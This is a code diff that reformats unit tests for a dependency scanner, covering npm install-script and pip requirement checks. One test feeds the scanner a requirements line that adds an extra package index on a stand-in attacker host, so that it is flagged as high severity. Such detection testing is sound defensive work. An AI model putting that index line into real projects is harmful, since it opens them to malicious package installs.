@@ -82,8 +82,10 @@ class NpmTest(unittest.TestCase):
         findings = by_rule(scan("package.json", text), "dependency.install-script")
         self.assertEqual(
             sorted((f.title, f.severity) for f in findings),
-            [("npm postinstall script added", Severity.HIGH),
-             ("npm prepare script added", Severity.MEDIUM)],
+            [
+                ("npm postinstall script added", Severity.HIGH),
+                ("npm prepare script added", Severity.MEDIUM),
+            ],
         )
 
     def test_invalid_json(self):
@@ -115,7 +117,9 @@ class PipTest(unittest.TestCase):
         self.assertEqual(len(by_rule(findings, "dependency.external-source")), 2)
 
     def test_extra_index_url(self):
-        findings = scan("requirements.txt", "--extra-index-url https://evil.example/simple\nrequests\n")
+        findings = scan(
+            "requirements.txt", "--extra-index-url https://evil.example/simple\nrequests\n"
+        )
         self.assertEqual(by_rule(findings, "dependency.index-url")[0].severity, Severity.HIGH)
 
     def test_dev_requirement_files(self):
@@ -124,8 +128,9 @@ class PipTest(unittest.TestCase):
         self.assertEqual(by_rule(findings, "dependency.unpinned")[0].severity, Severity.LOW)
 
     def test_parse_requirement(self):
-        self.assertEqual(parse_requirement("requests[security]>=2 ; python_version>'3'"),
-                         ("requests", ">=2"))
+        self.assertEqual(
+            parse_requirement("requests[security]>=2 ; python_version>'3'"), ("requests", ">=2")
+        )
         self.assertIsNone(parse_requirement("# note"))
         self.assertIsNone(parse_requirement("-r base.txt"))
 
